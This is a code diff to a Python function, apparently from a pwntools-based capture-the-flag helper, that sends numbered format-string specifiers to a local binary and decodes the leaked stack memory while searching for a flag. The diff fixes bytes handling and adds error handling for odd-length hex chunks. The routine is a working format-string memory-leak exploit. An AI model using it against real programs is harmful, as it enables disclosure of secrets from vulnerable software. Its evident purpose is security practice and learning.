@@ -18,6 +18,9 @@ def checkLeak(binary_name, properties, leak_format) -> bytes:
 
     format_count = base_input_string.count(b"_%" + format_specifier)
 
+    hex_digits = string.hexdigits.encode()
+    printable_bytes = frozenset(string.printable.encode())
+
     for i in range(int(run_count / format_count) + 1):
         input_string = base_input_string
 
@@ -88,8 +91,8 @@ def checkLeak(binary_name, properties, leak_format) -> bytes:
             for j in range(format_count):
                 iter_num = (i * format_count) + j
                 input_string = input_string.replace(
-                    b"_%x", b"_%{}$".format(iter_num) + format_specifier, 1
-                ).rstrip("\x00")
+                    b"_%x", b"_%d$" % iter_num + format_specifier, 1
+                ).rstrip(b"\x00")
 
             # Create local process
             proc = process([binary_name, input_string])
@@ -105,21 +108,30 @@ def checkLeak(binary_name, properties, leak_format) -> bytes:
             # 4. hex to ascii converstion
             data_leaks = results.split(b"_")
             data_leaks = [
-                x[0:8] if all([y in string.hexdigits for y in x]) else b""
+                x[0:8] if all(y in hex_digits for y in x) else b""
                 for x in data_leaks
             ]
             data_leaks = [
                 b"".join([y[x : x + 2] for x in range(0, len(y), 2)][::-1])
                 for y in data_leaks
             ]
-            data_leaks = [binascii.unhexlify(x) for x in data_leaks]
+
+            try:
+                data_leaks = [binascii.unhexlify(x) for x in data_leaks]
+            except binascii.Error:
+                print("[~] Odd length string detected... Skipping")
+                temp_data = []
+                for x in data_leaks:
+                    try:
+                        temp_data.append(binascii.unhexlify(x))
+                    except binascii.Error:
+                        print("[+] Bad chunk {}".format(x))
+                data_leaks = temp_data
 
             full_string += b"".join(data_leaks)
 
             # Only return printable ASCII
-            full_string = b"".join(
-                [x if x in string.printable else b"" for x in full_string]
-            )
+            full_string = bytes(x for x in full_string if x in printable_bytes)
 
         # Dumb check for finding flag
         if re.match(leak_format, full_string):
